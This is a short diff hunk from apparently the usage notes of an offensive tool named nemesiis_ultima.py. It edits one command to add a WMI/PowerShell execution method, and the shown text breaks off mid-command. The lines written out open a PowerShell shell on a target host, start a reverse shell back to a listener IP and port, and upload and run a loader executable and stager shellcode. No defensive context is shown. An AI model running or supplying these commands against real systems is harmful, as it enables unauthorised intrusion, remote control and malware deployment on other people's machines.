@@ -98,7 +98,7 @@ python3 nemesiis_ultima.py shell -t http://192.168.100.60 --shell-type ps
 python3 nemesiis_ultima.py rev -t http://192.168.100.60 -L 192.168.100.12 -P 20099
 
 # 5. Upload + execute a loader
-python3 nemesiis_ultima.py run -t http://192.168.100.60 -f loader.exe
+python3 nemesiis_ultima.py run -t http://192.168.100.60 -f loader.exe --method wmi-ps
 
 # 6. Upload + execute shellcode (URL download, WMI spawn)
 python3 nemesiis_ultima.py run -t http://192.168.100.60 -f stager.bin \
